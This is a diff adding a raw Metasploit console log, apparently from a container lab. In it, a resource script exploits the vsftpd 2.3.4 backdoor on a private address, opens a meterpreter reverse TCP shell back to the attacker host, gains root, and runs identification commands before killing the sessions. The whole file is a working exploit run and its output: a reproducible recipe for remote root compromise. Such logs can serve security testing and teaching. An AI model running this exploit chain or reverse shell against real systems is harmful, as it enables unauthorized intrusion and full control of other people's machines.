@@ -1,0 +1,52 @@
+This copy of metasploit-framework is more than two weeks old.
+ Consider running 'msfupdate' to update to the latest version.
+[1m[34m[*][0m Processing loot/vsftpd.rc for ERB directives.
+resource (loot/vsftpd.rc)> use exploit/unix/ftp/vsftpd_234_backdoor
+[0m[1m[34m[*][0m Using configured payload cmd/linux/http/x86/meterpreter_reverse_tcp
+resource (loot/vsftpd.rc)> set RHOSTS 172.28.0.10
+[0mRHOSTS => 172.28.0.10
+resource (loot/vsftpd.rc)> set RPORT 21
+[0mRPORT => 21
+resource (loot/vsftpd.rc)> set LHOST 172.28.0.1
+[0mLHOST => 172.28.0.1
+resource (loot/vsftpd.rc)> run
+[0m[1m[34m[*][0m Started reverse TCP handler on 172.28.0.1:4444
+[1m[32m[+][0m 172.28.0.10:21 - Backdoor has been spawned!
+[0m[0m[1m[34m[*][0m Meterpreter session 1 opened (172.28.0.1:4444 -> 172.28.0.10:44266) at 2026-12-05 12:24:21 +0000
+
+[0m[?1034h[4mmeterpreter[0m > getuid
+[0mServer username: root
+[4mmeterpreter[0m > sysinfo
+[0mComputer     : 10c9bd262597
+OS           : Ubuntu 8.04 (Linux 7.0.0-1014-aws)
+Architecture : x64
+BuildTuple   : i486-linux-musl
+Meterpreter  : x86/linux
+[4mmeterpreter[0m > shell
+[0mProcess 1146 created.
+Channel 1 created.
+uid=0(root) gid=0(root)
+Linux 10c9bd262597 7.0.0-1014-aws #14~24.04.1-Ubuntu SMP PREEMPT Fri Sep 18 21:24:59 UTC 2026 x86_64 GNU/Linux
+10c9bd262597
+[4mmeterpreter[0m > background
+[0m[1m[34m[*][0m Backgrounding session 1...
+resource (loot/vsftpd.rc)> sleep 3
+[0mresource (loot/vsftpd.rc)> sessions -l
+[0m
+Active sessions
+===============
+
+  Id  Name  Type                   Information          Connection
+  --  ----  ----                   -----------          ----------
+  1         meterpreter x86/linux  root @ 10c9bd262597  172.28.0.1:4444 -> 172.28.0.10:44266 (172.28.0.10)
+
+resource (loot/vsftpd.rc)> sessions -c "id; uname -a; hostname" -i 1
+[0m[1m[34m[*][0m Running 'id; uname -a; hostname' on meterpreter session 1 (172.28.0.10)
+uid=0(root) gid=0(root)
+Linux 10c9bd262597 7.0.0-1014-aws #14~24.04.1-Ubuntu SMP PREEMPT Fri Sep 18 21:24:59 UTC 2026 x86_64 GNU/Linux
+10c9bd262597
+resource (loot/vsftpd.rc)> sessions -K
+[0m[1m[34m[*][0m Killing all sessions...
+[1m[34m[*][0m 172.28.0.10 - Meterpreter session 1 closed.
+resource (loot/vsftpd.rc)> exit
+[0m
